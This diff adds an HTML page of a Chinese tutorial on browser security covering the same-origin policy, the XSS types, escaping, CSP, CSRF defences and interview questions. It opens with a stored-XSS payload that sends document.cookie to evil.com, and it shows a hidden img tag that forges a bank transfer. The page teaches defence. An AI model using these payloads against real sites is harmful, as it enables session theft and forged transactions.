@@ -1,0 +1,105 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="description" content="同源策略到底防住了什么、又没防住什么？XSS 三种类型与手写转义函数、CSP 响应头的拦截逻辑、CSRF 与 XSS 的本质区别、为什么 HttpOnly 防 XSS 偷 Cookie 却防不了 CSRF，一次把浏览器安全模型讲成一张攻击-防御对照表。">
+<title>浏览器深入系列 07：浏览器安全 · JS·TS 与浏览器深入系列</title>
+<link rel="icon" type="image/svg+xml" href="../assets/favicon.svg">
+<link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+<header class="topbar">
+  <a class="brand" href="../index.html"><span class="logo">JS</span><span>JS·TS 与浏览器深入系列</span></a>
+  <nav>
+    <a href="../index.html">首页</a>
+    <a href="../js-ts/index.html">JS·TS 深入系列</a><a href="../browser/index.html">浏览器深入系列</a><a href="../engine/index.html">引擎深入系列</a>
+  </nav>
+</header>
+<main class="article">
+  <div class="breadcrumb"><a href="../index.html">首页</a> / <a href="../browser/index.html">浏览器深入系列</a> / 浏览器深入系列 07：浏览器安全</div>
+  <div class="article-head">
+    <span class="badge purple">高级</span>
+    <h1>浏览器深入系列 07：浏览器安全</h1>
+    <p class="digest">同源策略到底防住了什么、又没防住什么？XSS 三种类型与手写转义函数、CSP 响应头的拦截逻辑、CSRF 与 XSS 的本质区别、为什么 HttpOnly 防 XSS 偷 Cookie 却防不了 CSRF，一次把浏览器安全模型讲成一张攻击-防御对照表。</p>
+  </div>
+  <div class="article-layout">
+    <aside class="toc"><div class="toc-title">目录</div><a href="#开场-一个评论框引发的血案">开场：一个评论框引发的血案</a><a href="#一-同源策略-浏览器的安全地基">一、同源策略：浏览器的安全地基</a><a href="#二-xss-把数据当代码执行">二、XSS：把数据当代码执行</a><a href="#三-csrf-借你的身份-发你的请求">三、CSRF：借你的身份，发你的请求</a><a href="#四-其余高频防线速览">四、其余高频防线速览</a><a href="#五-面试高频">五、面试高频</a><a href="#小结">小结</a></aside>
+    <article class="markdown"><h2 id="开场-一个评论框引发的血案">开场：一个评论框引发的血案</h2>
+<div class="code-block"><div class="code-lang">js</div><pre><code class="language-javascript">// 后端把用户评论原样存库，前端原样渲染：
+commentEl.innerHTML = comment // comment 来自任意用户的输入
+
+// 某用户提交了这条「评论」：
+// &lt;img src=x onerror="fetch('https://evil.com?cookie=' + document.cookie)"&gt;</code></pre></div>
+<p>下一个看到这条评论的每个用户，Cookie 都被发到了攻击者的服务器。这就是 XSS（跨站脚本攻击）——<strong>用户输入的「数据」被当成了「代码」执行</strong>。</p>
+<p>这一篇建立一张完整的攻防地图：同源策略是地基，XSS/CSRF 是两大主攻方向，CSP/HttpOnly/SameSite 是对应防线。</p>
+<h2 id="一-同源策略-浏览器的安全地基">一、同源策略：浏览器的安全地基</h2>
+<p>同源 = 协议 + 域名 + 端口全相同。同源策略规定：<strong>跨源的「读」一律禁止，跨源的「写/嵌入」大多允许</strong>：</p>
+<div class="table-wrap"><table><thead><tr><th>操作</th><th>跨源结果</th><th>原因</th></tr></thead><tbody><tr><td>读 iframe 里的 DOM / <code class="inline">window</code> 变量</td><td>❌ 禁止</td><td>泄露别的站点的数据</td></tr><tr><td>读跨源 Ajax 响应</td><td>❌ 禁止（CORS 是放行机制）</td><td>同上</td></tr><tr><td><code class="inline">&lt;img&gt;</code> <code class="inline">&lt;script&gt;</code> <code class="inline">&lt;link&gt;</code> 嵌入加载</td><td>✅ 允许</td><td>老网络生态的兼容，且是「嵌入」不是「读」</td></tr><tr><td>写 Cookie / 提交表单 / 跳转</td><td>✅ 允许</td><td>「写」不直接返回信息给攻击者</td></tr></tbody></table></div>
+<p>注意两个推论：<strong>同源策略防的是「读」，不是「发」</strong>——这正是 CSRF 能存在的原因（下一节）；同时 CORS 不是「开启跨域」的开关，而是<strong>同源策略的放行例外机制</strong>：服务器通过响应头告诉浏览器「这个源允许读」。</p>
+<h2 id="二-xss-把数据当代码执行">二、XSS：把数据当代码执行</h2>
+<p><strong>三种类型</strong>按「脚本从哪来」区分：</p>
+<div class="table-wrap"><table><thead><tr><th>类型</th><th>注入位置</th><th>例子</th></tr></thead><tbody><tr><td>存储型</td><td>恶意脚本<strong>存进数据库</strong>，每个访问者中招</td><td>评论框注入（开场案例）</td></tr><tr><td>反射型</td><td>恶意脚本在 <strong>URL 参数</strong>里，服务端原样拼进响应</td><td><code class="inline">?q=&lt;script&gt;...</code>，需诱导点击</td></tr><tr><td>DOM 型</td><td>纯前端：JS 把不可信数据写进 <code class="inline">innerHTML</code> 等危险 API</td><td>前端路由渲染 URL 参数</td></tr></tbody></table></div>
+<p><strong>防御第一层：永远不要把不可信数据当 HTML 渲染</strong>。</p>
+<div class="code-block"><div class="code-lang">js</div><pre><code class="language-javascript">el.textContent = userInput   // ✅ textContent 只当文本，天然免疫
+el.innerHTML = userInput     // ❌ 危险 API</code></pre></div>
+<p>必须用 <code class="inline">innerHTML</code> 时（富文本场景），先转义。手写最小转义函数：</p>
+<div class="code-block"><div class="code-lang">js</div><pre><code class="language-javascript">function escapeHTML(str) {
+  return str
+    .replaceAll('&amp;', '&amp;amp;')  // 必须先转义 &amp;，避免吃掉后面的实体
+    .replaceAll('&lt;', '&amp;lt;')
+    .replaceAll('&gt;', '&amp;gt;')
+    .replaceAll('"', '&amp;quot;')
+    .replaceAll("'", '&amp;#39;')
+}</code></pre></div>
+<p>五个字符、先 <code class="inline">&amp;</code> 后其余，顺序错了会产生双重转义。现代框架（React/Vue）默认对所有插值转义，<code class="inline">dangerouslySetInnerHTML</code>/<code class="inline">v-html</code> 这类「逃生舱」名字起得就很说明问题。</p>
+<p><strong>防御第二层：CSP（Content-Security-Policy）</strong>——从「允许一切，逐个堵」反转为「默认禁止，逐个放行」：</p>
+<div class="code-block"><pre><code>Content-Security-Policy:
+  default-src 'self';            ← 资源默认只能来自同源
+  script-src 'self' 'nonce-4AEinG...'; ← JS 只允许本域 + 带这个一次性随机号的内联脚本
+  img-src 'self' data: https://img.cdn.com;
+  object-src 'none';             ← 禁 Flash/object 嵌入
+  frame-ancestors 'none';        ← 禁止被别人 iframe（防点击劫持）</code></pre></div>
+<p>CSP 的关键洞察：<strong>即使攻击者注入了 <code class="inline">&lt;script&gt;</code>，浏览器也会因「来源不在白名单」而拒绝执行</strong>。<code class="inline">'nonce-xxx'</code> 机制让「内联脚本必须带服务端生成的随机号」成为可能， <code class="inline">'unsafe-inline'</code> 一旦出现内联防线就形同虚设。</p>
+<h2 id="三-csrf-借你的身份-发你的请求">三、CSRF：借你的身份，发你的请求</h2>
+<p>CSRF（跨站请求伪造）的模型与 XSS 完全不同——<strong>它不偷任何东西，它「借用」</strong>：</p>
+<div class="code-block"><div class="code-lang">html</div><pre><code class="language-xml">&lt;!-- 攻击者网站上的一个页面 --&gt;
+&lt;img src="https://bank.com/transfer?to=attacker&amp;amount=10000" hidden&gt;</code></pre></div>
+<p>受害者登录过 bank.com（Cookie 还活着）→ 访问攻击者页面 → 浏览器自动带上 bank.com 的 Cookie 发出请求 → 转账完成。<strong>攻击者全程没拿到 Cookie，也没读任何响应</strong>——它只需要「浏览器替他发出带凭证的写请求」，而同源策略对「发请求」根本不管（见第一节）。</p>
+<p><strong>防御体系</strong>（多层叠加）：</p>
+<ol>
+<li><strong><code class="inline">SameSite</code> Cookie 属性</strong>：<code class="inline">SameSite=Lax</code>（Chrome 默认）下跨站的 GET 导航会带 Cookie，但跨站的表单 POST/Ajax 不带；<code class="inline">Strict</code> 全不带（副作用是外链进入也要重新登录）；<code class="inline">None</code> 必须配 <code class="inline">Secure</code>。<strong>这是浏览器层的根防御</strong>；</li>
+<li><strong>CSRF Token</strong>：服务端下发表单一个随机 token，提交时校验——攻击者无法读到你站点的 token（同源策略保护），伪造的请求自然缺 token；</li>
+<li><strong>校验 <code class="inline">Origin</code>/<code class="inline">Referer</code> 头</strong>：服务端检查请求来源站点是否可信，作为辅助防线；</li>
+<li><strong>关键操作二次确认</strong>：改密码要输旧密码、转账要短信验证码——即使 CSRF 得逞也造成不了实质破坏。</li>
+</ol>
+<p><strong>XSS 与 CSRF 的一句话对比</strong>：XSS 偷身份（拿凭证冒充你），CSRF 借身份（不拿凭证借你的浏览器）；HttpOnly 能挡 XSS 偷 Cookie，但<strong>挡不住 CSRF</strong>——因为 CSRF 根本不需要读 Cookie，浏览器会自动带上。</p>
+<h2 id="四-其余高频防线速览">四、其余高频防线速览</h2>
+<div class="table-wrap"><table><thead><tr><th>威胁</th><th>防御</th><th>原理</th></tr></thead><tbody><tr><td>点击劫持（诱导点击被 iframe 的页面）</td><td><code class="inline">X-Frame-Options: DENY</code> 或 CSP <code class="inline">frame-ancestors 'none'</code></td><td>禁止本页被第三方 iframe 嵌套</td></tr><tr><td>中间人窃听</td><td>全站 HTTPS + HSTS</td><td>HSTS 强制浏览器一段时间内只走 HTTPS</td></tr><tr><td>原型污染等 JS 层攻击</td><td>不 merge 不可信对象、<code class="inline">Object.create(null)</code></td><td>见原型链篇</td></tr><tr><td>第三方脚本供应链</td><td>SRI：<code class="inline">&lt;script integrity="sha384-..."&gt;</code></td><td>资源哈希不匹配则拒绝执行</td></tr><tr><td>localStorage 里的敏感数据</td><td>敏感凭证放 HttpOnly Cookie，别放 Web Storage</td><td>XSS 下一行代码就能 <code class="inline">localStorage.getItem</code></td></tr></tbody></table></div>
+<p>一个实战提醒：<strong><code class="inline">postMessage</code> 要校验来源</strong>。跨 iframe 通信的 <code class="inline">event.origin</code> 不校验，等于给任意网站开了数据接口。</p>
+<h2 id="五-面试高频">五、面试高频</h2>
+<div class="table-wrap"><table><thead><tr><th>题目</th><th>一句话答法</th></tr></thead><tbody><tr><td>同源策略防什么不防什么</td><td>防跨源「读」（DOM/Ajax 响应）；不防「写」（表单提交、资源嵌入），这是 CSRF 存在的缝隙</td></tr><tr><td>XSS 三种类型区别</td><td>存储型入库持久、反射型藏在 URL 需诱导、DOM 型纯前端 innerHTML 注入</td></tr><tr><td>XSS 与 CSRF 的本质区别</td><td>XSS 是「注入代码在受害站执行」偷凭证；CSRF 是「借受害者的浏览器发写请求」，不读也不偷</td></tr><tr><td>HttpOnly 防 CSRF 吗</td><td>不防；它只防 JS 读 Cookie（XSS 窃取），CSRF 的 Cookie 由浏览器自动携带，无需 JS</td></tr><tr><td>CSP 是什么机制</td><td>白名单式内容安全策略：声明合法资源来源与内联脚本 nonce，注入的脚本因不在白名单被拒执行</td></tr><tr><td>CSRF 防御有哪几层</td><td>SameSite Cookie、CSRF Token、Origin/Referer 校验、关键操作二次确认</td></tr><tr><td>为什么 JSON API 也会有 CSRF 风险</td><td>只要服务端把带 Cookie 的跨源请求当合法请求处理就有风险；token/SameSite 缺一不可</td></tr></tbody></table></div>
+<h2 id="小结">小结</h2>
+<ol>
+<li>同源策略是地基：防「读」不防「写」，CORS 是它的放行机制，CSRF 钻的正是「写」的空子；</li>
+<li>XSS 的铁律是不可信数据永不进 HTML 通道：textContent 优先、富文本先转义、CSP 兜底；</li>
+<li>CSRF 防的是「借浏览器发请求」：SameSite 是根防御，token 是应用层保险，二次确认保关键操作；</li>
+<li>安全是纵深防御：任何单层（转义/CSP/SameSite）都可能被绕过，重要防线永远叠两层以上。</li>
+</ol>
+<p>下一篇是这个系列的收束篇：Web Components 怎么造「原生组件」、Service Worker 如何接管网络、以及小程序和 JSBridge 跨端方案背后的同一套原理。</p><section class="demo-section">
+    <div class="demo-head"><h2>动手试试 · 交互 Demo：XSS 注入现场与转义防御</h2><a class="demo-open" href="../demos/19-security.html" target="_blank" rel="noopener">全屏打开 ↗</a></div>
+    <iframe class="demo-frame" src="../demos/19-security.html" title="交互 Demo：XSS 注入现场与转义防御" loading="lazy"></iframe>
+    <p class="demo-tip">这是一个可以直接点击、输入的真实交互页面。</p>
+  </section><div class="article-nav">
+    <a class="prev" href="../browser/18-浏览器06-性能优化与WebVitals.html">← 浏览器深入系列 06：性能优化与 Web Vitals</a>
+    <a class="next" href="../browser/20-浏览器08-进阶能力与跨端原理.html">浏览器深入系列 08：进阶能力与跨端原理 →</a>
+  </div></article>
+  </div>
+</main>
+<footer class="footer">
+  <p>JS·TS 与浏览器深入系列 · 持续更新</p>
+</footer>
+<script src="../assets/highlight.min.js"></script>
+<script src="../assets/app.js"></script>
+</body>
+</html>
